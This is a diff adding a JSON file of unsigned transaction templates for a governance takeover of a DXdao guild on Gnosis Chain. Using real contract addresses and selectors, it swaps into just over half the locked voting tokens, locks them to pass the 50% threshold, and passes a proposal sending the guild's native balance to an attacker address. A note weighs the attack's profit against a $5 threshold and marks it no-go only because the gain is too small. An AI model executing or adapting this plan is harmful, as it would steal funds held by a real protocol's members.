@@ -1,0 +1,72 @@
+{
+  "chain_id": 100,
+  "network": "Gnosis Chain",
+  "pinned_block": 50049288,
+  "note": "Unsigned audit templates only; no keys/signatures. Placeholder attacker 0x0000000000000000000000000000000000000398. Generate real calldata with broadcast/script/Dxdao.s.sol. VERDICT NO-GO (one-shot gross 2.0499853 xDAI, all-in bridge net ~$1.99 < $5 threshold).",
+  "transactions": [
+    {
+      "step": "open-1-wrap",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0xe91D153E0b41518A2Ce8Dd3D7944Fa863463a97d",
+      "value": "<amountIn_wei; computed at pin 50049288 as 46155665326619848>",
+      "data_selector": "0xd0e30db0",
+      "decoded": "WXDAI.deposit{value: amountIn}()"
+    },
+    {
+      "step": "open-2-transfer",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0xe91D153E0b41518A2Ce8Dd3D7944Fa863463a97d",
+      "value": "0",
+      "data_selector": "0xa9059cbb",
+      "decoded": "WXDAI.transfer(DXswap pair 0xC0089390a8969330600bD9545897Dc8eb490Ef88, amountIn)"
+    },
+    {
+      "step": "open-3-swap",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0xC0089390a8969330600bD9545897Dc8eb490Ef88",
+      "value": "0",
+      "data_selector": "0x022c0d9f",
+      "decoded": "pair.swap(lockAmount=totalLocked+1=71000000000000001, 0, attacker, 0x)"
+    },
+    {
+      "step": "open-4-approve",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0xb90D6bec20993Be5d72A5ab353343f7a0281f158",
+      "value": "0",
+      "data_selector": "0x095ea7b3",
+      "decoded": "xDXD.approve(TokenVault 0xcA85D6f8eDc4CEc0E92D3D4bE74aF569B5786eF6, lockAmount)"
+    },
+    {
+      "step": "open-5-lock",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x99Fa013188d5f1dB6836Ee8805Ef37BE70ff10BE",
+      "value": "0",
+      "data_selector": "0x6e27d889",
+      "decoded": "DXD Guild.lockTokens(lockAmount); totalLocked -> 142000000000000001; votingPower=71000000000000001 > 50% execution threshold 71000000000000000"
+    },
+    {
+      "step": "propose",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x99Fa013188d5f1dB6836Ee8805Ef37BE70ff10BE",
+      "value": "0",
+      "data_selector": "0x13108d74",
+      "decoded": "createProposal([attacker],[0x00000000],[guildNativeBalance],1,\"DXdao guild takeover PoC\",\"ipfs://dxdao-snapshot-guild-poc\")"
+    },
+    {
+      "step": "vote",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x99Fa013188d5f1dB6836Ee8805Ef37BE70ff10BE",
+      "value": "0",
+      "data_selector": "0x16bbecde",
+      "decoded": "setVote(PROPOSAL_ID, 1, 71000000000000001)"
+    },
+    {
+      "step": "end",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x99Fa013188d5f1dB6836Ee8805Ef37BE70ff10BE",
+      "value": "0",
+      "data_selector": "0xb3b47061",
+      "decoded": "endProposal(PROPOSAL_ID) after proposal endTime (>300s after proposal creation); sends guildNativeBalance to attacker EOA via call{value}(0x00000000)"
+    }
+  ]
+}
